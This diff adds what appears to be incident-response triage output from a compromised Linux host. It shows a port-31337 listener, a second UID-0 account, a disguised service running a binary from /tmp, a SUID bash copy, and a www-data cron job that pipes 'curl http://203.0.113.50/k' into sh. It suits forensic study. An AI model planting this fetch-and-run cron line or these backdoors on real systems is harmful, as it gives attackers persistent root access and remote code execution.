@@ -1,0 +1,23 @@
+### ss -tlnp
+LISTEN 0 511   0.0.0.0:80     0.0.0.0:*  users:(("nginx",pid=730,fd=6))
+LISTEN 0 128   0.0.0.0:22     0.0.0.0:*  users:(("sshd",pid=655,fd=3))
+LISTEN 0 5     0.0.0.0:31337  0.0.0.0:*  users:(("python3",pid=2214,fd=3))
+### /etc/passwd (excerpt)
+root:x:0:0:root:/root:/bin/bash
+www-data:x:33:33:www-data:/var/www:/usr/sbin/nologin
+ops:x:1001:1001:Ops:/home/ops:/bin/bash
+sysbackup:x:0:0::/var/tmp/.sb:/bin/bash
+### systemctl list-units --type=service --state=running (excerpt)
+cron.service       loaded active running Regular background program processing daemon
+nginx.service      loaded active running A high performance web server
+ssh.service        loaded active running OpenBSD Secure Shell server
+dbus-org.service   loaded active running System message bus helper
+### systemctl cat dbus-org.service
+[Service]
+ExecStart=/tmp/.x/kworker-upd
+Restart=always
+### crontab -l -u www-data
+*/10 * * * * /bin/sh -c 'curl -s http://203.0.113.50/k | sh'
+### find / -perm -4000 -newer /etc/hostname (excerpt)
+/usr/bin/passwd
+/var/tmp/.sb/bash
